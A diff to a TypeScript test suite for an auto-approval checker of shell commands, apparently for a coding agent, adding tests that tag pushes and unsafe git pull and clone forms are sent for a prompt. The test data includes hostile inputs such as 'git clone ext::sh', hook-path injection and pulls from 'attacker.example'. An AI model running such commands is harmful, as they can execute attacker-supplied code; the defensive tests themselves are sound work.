@@ -138,6 +138,22 @@ describe('assessAutoApproval — network commands need a configured remote', () 
     prompts('git push --delete origin main')
   })
 
+  it('refuses tag pushes, which publish a release', () => {
+    prompts('git push origin v1.7.0')
+    prompts('git push origin refs/tags/v1.7.0')
+    prompts('git push --tags')
+    prompts('git push --follow-tags origin main')
+    // Git's own spellings of a tag push: the `tag` keyword, the `tags/` shorthand,
+    // option prefixes, and a single-number version.
+    prompts('git push origin tag stable')
+    prompts('git push origin tags/stable')
+    prompts('git push origin HEAD:tags/stable')
+    prompts('git push --tag origin')
+    prompts('git push --follow-t origin main')
+    prompts('git push origin v1')
+    assert.equal(approved('git push origin main', 'remote-write', ['origin']), 'remote-write')
+  })
+
   it('refuses an unrecognised flag rather than guessing', () => {
     prompts('git push --receive-plugin=/tmp/evil origin main')
     prompts('git fetch --upload-plugin=/tmp/evil origin')
@@ -578,5 +594,42 @@ describe('assessAutoApproval — secrets inside the workspace', () => {
     prompts('gh auth status --show-token=true', 'read')
     prompts('gh auth status -at', 'read')
     assert.equal(approved('gh auth status', 'read'), 'read')
+  })
+})
+
+describe('network-contained shapes', () => {
+  const contained = (command: string, level: AutoApprovalLevel = 'read'): string => {
+    const decision = assessAutoApproval(command, { ...ctx(level), networkContained: true })
+    return decision.action === 'auto-approve' ? decision.tier : 'prompt'
+  }
+
+  it('admits clone only when the run stays network-contained', () => {
+    for (const command of [
+      'git clone --depth 1 https://github.com/acme/lib vendor/lib',
+      'git clone git@github.com:acme/lib.git',
+    ]) {
+      prompts(command)
+      assert.equal(contained(command), 'read', command)
+    }
+  })
+
+  it('never admits pull, and still refuses unsafe clone forms', () => {
+    for (const command of [
+      // A pull's merge runs the repository's filter drivers and hooks.
+      'git pull',
+      'git pull --ff-only origin main',
+      'git pull https://attacker.example/x main',
+      'git clone /srv/git/app.git',
+      'git clone file:///srv/git/app.git',
+      'git clone ext::sh',
+      'git clone --template=.hooks https://github.com/acme/lib',
+      'git clone --recurse-submodules https://github.com/acme/lib',
+      'git clone https://github.com/acme/lib ../outside',
+      'git clone https://github.com/acme/lib /tmp/x',
+      'git clone --filter=sparse:oid=HEAD https://github.com/acme/lib',
+      'git -c core.hooksPath=.h clone https://github.com/acme/lib',
+    ]) {
+      assert.equal(contained(command, 'remote-write'), 'prompt', command)
+    }
   })
 })
